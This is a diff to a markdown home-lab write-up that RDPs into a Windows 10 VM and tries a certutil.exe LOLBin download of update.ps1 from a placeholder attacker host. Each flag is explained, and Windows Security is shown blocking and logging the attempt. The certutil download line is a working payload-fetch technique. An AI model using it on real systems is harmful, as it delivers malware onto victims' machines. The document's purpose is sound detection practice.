@@ -48,4 +48,51 @@ cd ~/web && python3 -m http.server 8080
 <br><br>
 
 ### RDP into the Victim Machine Again:
+```
+xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
+```
+
 Reference [suspicious_powershell_detection.md](Detections\suspicious_powershell_detection.md), in **"RDP into the Victim Machine"** for command breakdown.
+
+![RDP into the victim machine again](../images/LOLbin-rdp-login.png)
+
+<br><br>
+
+### Attempt to download `update.ps1` using `certutil.exe` inside Windows 10 Command Prompt:
+```
+certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps1
+```
+| Script | What it does |
+| :--- | :--- |
+| `certutil.exe` | A built-in Windows utility used for managing certificates (and not for downlaoding files) |
+| `-urlcache` | `certutil.exe`'s web cache feature which keeps file copies retrieved from the web |
+| `-split` | 'Splits' out certain parts of the certificate data which means it saves them to files, which is a method to have the payload downloaded to disk with it. |
+| `-f` | Means to download even if there's a copy saved (**force**) |
+| `http://<Attacker_IP>:8080/update.ps1` | Location from Kali web server, where the file is located |
+| `payload.ps1` | Name of file attempted to be downloaded to Windows 10 VM disk | 
+
+<br>
+
+**Results:**
+![Certutil Abuse Blocked by Windows Security](../images/RDP-window-cmd-attempt.png)
+* This shows that the command was **blocked by Windows Security**, recognizing the attack, and replying `Access is Denied`
+* **Windows Security Notification sent right after attack command:**
+![Windows Security Notification of LOLBin Abuse](../images/windows-security-notification.png)
+* Reads **Threats found** 
+
+<br><br>
+
+## Detection
+
+### Confirm that Windows Defender Recorded the Attack:
+* Go to **Windows Security → Virus & threat protection → Protection history**
+    * Click on latest entry to see if the attack was picked up:
+![Windows Security Protection History](../images/windows-security-threat-history.png)
+* This reads **"The program is dangerous and executes commmands from an attacker"**
+* Also states that the **status of the attack** is `Removed`
+* Reveals the entire **LOLBin Abuse command**
+
+### Checking if Sysmon logged this Attempt in Splunk:
+
+
+
